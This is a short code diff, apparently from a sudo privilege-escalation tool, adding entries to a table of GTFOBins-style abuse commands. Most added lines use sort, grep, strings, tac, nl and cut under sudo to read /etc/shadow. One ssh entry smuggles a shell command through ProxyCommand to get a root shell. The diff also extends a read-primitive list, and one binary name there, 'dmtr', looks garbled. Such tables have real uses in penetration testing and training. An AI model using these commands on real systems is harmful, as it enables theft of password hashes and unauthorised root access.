@@ -136,12 +136,21 @@ GTFOBINS: dict[str, dict[str, str]] = {
     "xxd": {"sudo": "sudo {p} /etc/shadow | xxd -r"},
     "od": {"sudo": "sudo {p} -An -c /etc/shadow"},
     "hexdump": {"sudo": "sudo {p} -C /etc/shadow"},
+    "sort": {"sudo": "sudo {p} /etc/shadow"},
+    "grep": {"sudo": "sudo {p} '' /etc/shadow"},
+    "strings": {"sudo": "sudo {p} /etc/shadow"},
+    "tac": {"sudo": "sudo {p} /etc/shadow"},
+    "nl": {"sudo": "sudo {p} /etc/shadow"},
+    "cut": {"sudo": "sudo {p} -d: -f1- /etc/shadow"},
+    # --- one more shell spawner --------------------------------------------
+    "ssh": {"sudo": "sudo {p} -o ProxyCommand=';sh 0<&2 1>&2' x"},
 }
 
 # Binaries whose exploit is a file read/write primitive, not a direct shell.
 # Flag them clearly so the user knows to expect manual steps.
 WRITE_PRIMITIVE = {"cp", "tee", "dd", "sed", "dmtr", "vim", "nano", "ed"}
-READ_PRIMITIVE = {"cat", "head", "tail", "base64", "base32", "xxd", "od", "hexdump"}
+READ_PRIMITIVE = {"cat", "head", "tail", "base64", "base32", "xxd", "od", "hexdump",
+                  "sort", "grep", "strings", "tac", "nl", "cut"}
 
 # Binaries that need an interactive follow-up keystroke after the command runs.
 HINTS = {
